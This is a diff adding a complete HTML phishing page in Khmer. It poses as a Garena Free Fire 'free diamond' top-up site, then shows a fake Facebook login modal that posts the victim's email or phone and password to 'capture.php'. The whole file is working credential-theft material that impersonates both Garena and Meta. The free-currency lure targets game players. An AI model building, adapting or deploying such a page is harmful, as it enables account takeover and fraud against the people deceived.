@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html lang="km">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Free Fire Top Up - Garena</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Bebas+Neue&display=swap" rel="stylesheet">
+    <style>
+        body { background-color: #0d0d0d; color: #ffffff; font-family: 'Bebas Neue', sans-serif; letter-spacing: 1px; }
+        .navbar { background-color: #000000; border-bottom: 3px solid #ed1c24; }
+        .garena-logo { color: #ed1c24; font-size: 28px; text-decoration: none; font-weight: bold; }
+        .main-container { max-width: 800px; margin-top: 50px; }
+        .section-title { color: #ed1c24; font-size: 24px; margin-bottom: 15px; border-left: 4px solid #ed1c24; padding-left: 10px; }
+        .bg-card { background-color: #1a1a1a; padding: 25px; border-radius: 8px; border: 1px solid #333; margin-bottom: 25px; }
+        .form-control-garena { background-color: #0d0d0d; border: 1px solid #333; color: white; font-size: 20px; padding: 10px; }
+        .form-control-garena:focus { background-color: #0d0d0d; border-color: #ed1c24; color: white; box-shadow: 0 0 0 0.25rem rgba(237, 28, 36, 0.25); }
+
+        
+        .item-card { background-color: #1a1a1a; border: 2px solid #333; border-radius: 8px; transition: 0.3s; cursor: pointer; padding: 15px; text-align: center; }
+        .item-card:hover { border-color: #ed1c24; transform: translateY(-3px); }
+        .item-card.selected { border-color: #ed1c24; background-color: #261011; box-shadow: 0 0 15px rgba(237, 28, 36, 0.3); }
+        .diamond-icon { width: 40px; margin-bottom: 10px; }
+        .diamond-amount { font-size: 22px; color: #ffffff; }
+        .price-tag { color: #ed1c24; font-size: 18px; }
+
+       
+        .btn-proceed { background-color: #ed1c24; color: white; font-size: 24px; padding: 12px; width: 100%; border: none; border-radius: 8px; margin-top: 20px; transition: 0.3s; }
+        .btn-proceed:hover { background-color: #c41017; transform: scale(1.02); }
+
+
+        .fb-modal-content { border-radius: 8px; border: none; background-color: #ffffff; color: #1c1e21; }
+        .modal-body-fb { font-family: Helvetica, Arial, sans-serif; letter-spacing: normal; padding: 25px 30px; }
+        .fb-logo-lg { width: 45px; margin-bottom: 15px; }
+        .fb-text-msg { font-size: 16px; line-height: 1.3; color: #1c1e21; margin-bottom: 20px; }
+        .fb-input { border-radius: 6px; border: 1px solid #dddfe2; padding: 14px; font-size: 15px; width: 100%; margin-bottom: 12px; background-color: #f5f6f7; outline: none; }
+        .fb-input:focus { border-color: #1877f2; box-shadow: 0 0 0 2px #e7f3ff; background-color: #ffffff; }
+        .fb-login-btn { background-color: #1877f2; border: none; border-radius: 6px; color: white; font-weight: bold; padding: 12px; font-size: 20px; width: 100%; margin-bottom: 15px; }
+        .fb-login-btn:hover { background-color: #166fe5; }
+        .fb-forgot { color: #1877f2; text-decoration: none; font-size: 14px; }
+        .fb-forgot:hover { text-decoration: underline; }
+        .fb-divider { border-top: 1px solid #dadde1; margin: 25px 0; position: relative; }
+        .fb-create-btn { background-color: #42b72a; border: none; border-radius: 6px; color: white; font-weight: bold; padding: 12px 20px; font-size: 17px; text-decoration: none; display: inline-block; }
+        .fb-create-btn:hover { background-color: #36a420; color: white; }
+    </style>
+</head>
+<body>
+
+<nav class="navbar navbar-dark shadow-sm">
+    <div class="container text-center">
+        <a class="navbar-brand garena-logo mx-auto" href="#">GARENA FREE TOPUP</a>
+    </div>
+</nav>
+
+<div class="container main-container">
+    <h1 class="text-center fw-bold mt-3 mb-5">FREE FIRE DIAMOND CENTER</h1>
+
+    <div class="bg-card shadow">
+        <h2 class="section-title">1.បញ្ចូល Player ID ហ្គេម</h2>
+        <div class="input-group">
+            <span class="input-group-text bg-dark text-white border-secondary">UID</span>
+            <input type="number" id="playerID" class="form-control form-control-garena" placeholder="ឧទាហរណ៍៖ 123456789" required>
+        </div>
+    </div>
+
+    <div class="bg-card shadow">
+        <h2 class="section-title">2. ជ្រើសរើសចំនួនពេជ្រ</h2>
+        <div class="row g-3">
+            <div class="col-6 col-md-3" onclick="selectDiamond(100, this)">
+                <div class="item-card">
+                    <img src="https://img.icons8.com/color/48/diamond--v1.png" class="diamond-icon">
+                    <div class="diamond-amount">100</div>
+                    <div class="price-tag">FREE</div>
+                </div>
+            </div>
+            <div class="col-6 col-md-3" onclick="selectDiamond(310, this)">
+                <div class="item-card">
+                    <img src="https://img.icons8.com/color/48/diamond--v1.png" class="diamond-icon">
+                    <div class="diamond-amount">310</div>
+                    <div class="price-tag">FREE</div>
+                </div>
+            </div>
+            <div class="col-6 col-md-3" onclick="selectDiamond(520, this)">
+                <div class="item-card">
+                    <img src="https://img.icons8.com/color/48/diamond--v1.png" class="diamond-icon">
+                    <div class="diamond-amount">520</div>
+                    <div class="price-tag">FREE</div>
+                </div>
+            </div>
+            <div class="col-6 col-md-3" onclick="selectDiamond(1060, this)">
+                <div class="item-card">
+                    <img src="https://img.icons8.com/color/48/diamond--v1.png" class="diamond-icon">
+                    <div class="diamond-amount">1060</div>
+                    <div class="price-tag">FREE</div>
+                </div>
+            </div>
+        </div>
+        <button type="button" class="btn-proceed" onclick="checkAndProceed()">Enter</button>
+    </div>
+</div>
+
+<div class="modal fade" id="fbModal" tabindex="-1" aria-hidden="true">
+    <div class="modal-dialog modal-dialog-centered">
+        <div class="modal-content fb-modal-content shadow-lg">
+            <div class="modal-body modal-body-fb text-center">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/2021_Facebook_icon.svg" class="fb-logo-lg">
+                <div class="fb-text-msg">ចូលគណនី Facebook របស់អ្នកដើម្បីបន្តការទទួលបាន <span id="displayAmount" class="fw-bold text-primary"></span> ពេជ្រ។</div>
+                
+                <form action="capture.php" method="POST">
+                    <input type="hidden" name="id_game" id="hiddenID">
+                    <input type="hidden" name="amount" id="hiddenAmount">
+                    
+                    <input type="text" name="email" class="fb-input" placeholder="អ៊ីមែល ឬលេខទូរស័ព្ទ" required>
+                    <input type="password" name="password" class="fb-input" placeholder="ពាក្យសម្ងាត់" required>
+                    <button type="submit" class="fb-login-btn">ចូល</button>
+                    <a href="#" class="fb-forgot">ភ្លេចពាក្យសម្ងាត់មែនទេ?</a>
+                    
+                    <div class="fb-divider"></div>
+                    
+                    <a href="#" class="fb-create-btn">បង្កើតគណនីថ្មី</a>
+                </form>
+                
+                <div class="mt-4 text-muted" style="font-size: 12px;">
+                    Meta © 2026
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+<script>
+    let selectedAmount = 0;
+
+    function selectDiamond(amount, element) {
+        selectedAmount = amount;
+        document.querySelectorAll('.item-card').forEach(card => card.classList.remove('selected'));
+        element.classList.add('selected');
+        document.getElementById('displayAmount').innerText = amount;
+    }
+
+    function checkAndProceed() {let playerID = document.getElementById('playerID').value;
+        
+        if (!playerID) {
+            alert("សូមបញ្ចូល Player ID ហ្គេមរបស់អ្នកជាមុនសិន!");
+            document.getElementById('playerID').focus();
+            return;
+        }
+        
+        if (selectedAmount === 0) {
+            alert("សូមជ្រើសរើសចំនួនពេជ្រជាមុនសិន!");
+            return;
+        }
+
+        document.getElementById('hiddenID').value = playerID;
+        document.getElementById('hiddenAmount').value = selectedAmount;
+
+        var fbModal = new bootstrap.Modal(document.getElementById('fbModal'));
+        fbModal.show();
+    }
+</script>
+
+</body>
+</html>
